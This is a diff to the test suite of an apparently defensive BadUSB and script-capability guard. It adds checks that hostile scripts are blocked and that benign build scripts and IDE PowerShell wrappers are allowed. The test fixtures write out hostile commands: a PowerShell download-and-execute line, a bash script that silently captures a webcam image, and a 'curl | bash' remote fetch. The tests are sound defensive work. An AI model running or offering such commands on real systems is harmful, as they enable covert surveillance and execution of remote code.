@@ -194,6 +194,22 @@ def run_tests() -> bool:
             f.write("@echo off\npowershell -w 1 -c iwr http://192.0.2.10/a.ps1 | iex\n")
         assert fguard.inspect_file(bat_evil).action == "BLOCK", "Malicious BAT file missed"
 
+        # Malicious Bash script & Hak5 Pager/Bunny framework script (.sh) run locally -> BLOCK
+        sh_evil = os.path.join(tmpdir, "cam_steal.sh")
+        with open(sh_evil, "w", encoding="utf-8") as f:
+            f.write("#!/bin/bash\nffmpeg -f v4l2 -i /dev/video0 snap.jpg\ncurl -s https://example.invalid/s.sh | bash\n")
+        assert fguard.inspect_file(sh_evil).action == "BLOCK", "Malicious .sh spy/download script missed"
+
+        sh_pager = os.path.join(tmpdir, "noise_maker.sh")
+        with open(sh_pager, "w", encoding="utf-8") as f:
+            f.write("#!/bin/bash\nresp=$(LIST_PICKER \"NOISE MAKER\" \"Cricket\")\nRINGTONE \"$resp\"\nCONFIRMATION_DIALOG \"Continue?\"\n")
+        assert fguard.inspect_file(sh_pager).action == "BLOCK", "Hak5 Pager payload .sh missed"
+
+        sh_ok = os.path.join(tmpdir, "build.sh")
+        with open(sh_ok, "w", encoding="utf-8") as f:
+            f.write("#!/bin/bash\necho 'Building bundle'\nls -la\n")
+        assert fguard.inspect_file(sh_ok).action == "ALLOW", "Benign .sh build script caused false positive"
+
         # ------------------------------------------------------------------
         # 3. Pre-ENTER Keystroke Replay with `cd <tmpdir>` CWD Tracking + Allow-Once
         # ------------------------------------------------------------------
@@ -211,7 +227,11 @@ def run_tests() -> bool:
         v_override = _type_command_headless(guard, "python totally_benign_update.py", hwnd=4242)
         assert v_override is not None and v_override.action == "ALLOW", "Allow-Once override failed for script"
 
-        print("[PASS] AST & Script Capability Guard + cd tracking + Allow-Once verified (12 checks)")
+        v_run_pager = _type_command_headless(guard, "bash noise_maker.sh", hwnd=4242)
+        assert v_run_pager is not None and v_run_pager.action == "BLOCK", f"bash noise_maker.sh should block: {v_run_pager}"
+        assert os.path.abspath(v_run_pager.target_file) == os.path.abspath(sh_pager)
+
+        print("[PASS] AST & Script Capability Guard + cd tracking + Allow-Once verified (16 checks)")
 
         # ------------------------------------------------------------------
         # 4. WindowsProcessGuard: Zero 'ducky' path FP + LOLBin + AST + C2 checks
@@ -232,6 +252,33 @@ def run_tests() -> bool:
         assert pguard.evaluate_spawn(
             99902, "python.exe", ["python.exe", "windows_agent/spectre_badusb_shield.py", "--background"]
         ) is None
+
+        # Must NEVER false-kill benign IDE wrappers / LanguageMode / Import-Module checks
+        assert pguard.evaluate_spawn(
+            99906,
+            "powershell.exe",
+            [
+                "powershell.exe",
+                "-NoProfile",
+                "-NonInteractive",
+                "-WindowStyle",
+                "Hidden",
+                "-Command",
+                'try { $ErrorActionPreference = "Stop"; if ($ExecutionContext.SessionState.LanguageMode -ne "FullLanguage") { exit 1 } } catch { exit 1 }',
+            ],
+            parent_name="Antigravity IDE.exe",
+        ) is None, "Regression: IDE LanguageMode probe false-killed"
+
+        assert pguard.evaluate_spawn(
+            99907,
+            "powershell.exe",
+            [
+                "powershell.exe",
+                "-Command",
+                "try { $OutputEncoding = [System.Text.UTF8Encoding]::new($false); [Console]::OutputEncoding = $OutputEncoding } catch {}; Get-Content logs\\badusb_shield.log -Tail 15",
+            ],
+            parent_name="agy.exe",
+        ) is None, "Regression: agy.exe UTF8Encoding shell wrapper false-killed"
 
         # Decoded hidden LOLBin spawned from Explorer after Win+R -> KILL
         t_lol = pguard.evaluate_spawn(
@@ -279,8 +326,8 @@ def run_tests() -> bool:
     # ------------------------------------------------------------------
     # 5. Extract targets & Windows CWD / PowerShell Hardening Helper Check
     # ------------------------------------------------------------------
-    targets = extract_script_targets('cmd /c "python my_script.py" && powershell -File setup.ps1')
-    assert ("python", "my_script.py") in targets and ("powershell", "setup.ps1") in targets
+    targets = extract_script_targets('cmd /c "python my_script.py" && powershell -File setup.ps1 && wsl bash build.sh')
+    assert ("python", "my_script.py") in targets and ("powershell", "setup.ps1") in targets and ("bash", "build.sh") in targets
     assert get_foreground_cwds(0) == []
 
     harden_ps1 = os.path.join(REPO_ROOT, "scripts", "harden_windows.ps1")
